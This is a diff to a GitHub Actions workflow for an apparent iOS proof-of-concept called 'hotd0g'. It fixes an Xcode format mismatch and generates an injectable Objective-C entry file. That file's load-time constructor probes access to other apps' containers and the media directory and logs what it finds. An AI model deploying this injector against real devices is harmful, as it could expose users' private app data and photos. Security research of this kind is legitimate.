@@ -17,6 +17,20 @@ jobs:
       - name: Show Xcode version (project needs a recent Xcode)
         run: xcodebuild -version
 
+      # Fix for log 133731956413: macos-latest currently ships Xcode 26.6,
+      # which refuses upstream's format-110 (Xcode 27) project:
+      #   "cannot be opened because it is in a future Xcode project file format (110)"
+      # The project uses no format-110-only features (file-system-synchronized
+      # groups exist since Xcode 16 / format 77), so downgrade the header
+      # number on the runner copy only. Harmless if runner ever gets Xcode 27.
+      - name: Downgrade project format 110 -> 77 for Xcode 26
+        run: |
+          perl -i -pe 's/objectVersion = 110;/objectVersion = 77;/' \
+            poc/hotd0g.xcodeproj/project.pbxproj
+          perl -i -pe 's/LastUpgradeCheck = 2700;/LastUpgradeCheck = 2600;/' \
+            poc/hotd0g.xcodeproj/project.pbxproj
+          grep -n 'objectVersion\|LastUpgradeCheck' poc/hotd0g.xcodeproj/project.pbxproj
+
       - name: Build unsigned .app
         run: |
           xcodebuild -project poc/hotd0g.xcodeproj \
@@ -47,6 +61,43 @@ jobs:
     runs-on: macos-latest
     steps:
       - uses: actions/checkout@v4
+
+      # Fix for log 133731956413 Path B:
+      #   clang: error: no such file or directory: 'injector/Hotd0gEntry.m'
+      # The file was not uploaded to the fork. Generate it here if missing
+      # so uploading only this workflow file is enough. If you DID upload
+      # injector/Hotd0gEntry.m, your copy wins and this step is a no-op.
+      - name: Ensure injector/Hotd0gEntry.m exists
+        run: |
+          if [ ! -f injector/Hotd0gEntry.m ]; then
+            echo "injector/Hotd0gEntry.m missing in fork - generating bundled copy"
+            mkdir -p injector
+            cat > injector/Hotd0gEntry.m <<'EOF'
+          #import <Foundation/Foundation.h>
+          #import "Hotd0gShim.h"
+          static void HDWriteResults(NSDictionary *results) {
+              NSError *jsonErr = nil;
+              NSData *json = [NSJSONSerialization dataWithJSONObject:results options:NSJSONWritingPrettyPrinted error:&jsonErr];
+              NSString *text = json ? [[NSString alloc] initWithData:json encoding:NSUTF8StringEncoding] : [results description];
+              NSLog(@"[hotd0g-injected] %@", text);
+              NSString *docs = NSSearchPathForDirectoriesInDomains(NSDocumentDirectory, NSUserDomainMask, YES).firstObject;
+              NSString *out = [docs stringByAppendingPathComponent:@"hotd0g_result.txt"];
+              [text writeToFile:out atomically:YES encoding:NSUTF8StringEncoding error:nil];
+              NSLog(@"[hotd0g-injected] wrote %@", out);
+          }
+          __attribute__((constructor)) static void HDEntryInit(void) {
+              dispatch_after(dispatch_time(DISPATCH_TIME_NOW, (int64_t)(2.0 * NSEC_PER_SEC)), dispatch_get_global_queue(QOS_CLASS_DEFAULT, 0), ^{
+                  NSMutableDictionary *results = [NSMutableDictionary dictionary];
+                  results[@"identity"] = hd_identity();
+                  results[@"connect"] = hd_connect();
+                  results[@"containers"] = hd_photos_grant(@"/private/var/mobile/Containers/Data/Application");
+                  results[@"media"] = hd_photos_grant(@"/private/var/mobile/Media");
+                  HDWriteResults(results);
+              });
+          }
+          EOF
+          fi
+          ls -lh injector/Hotd0gEntry.m poc/hotd0g/Hotd0gShim.h poc/hotd0g/Hotd0gShim.m
 
       - name: Compile injectable dylib (no project file needed -> works on older Xcode too)
         run: |
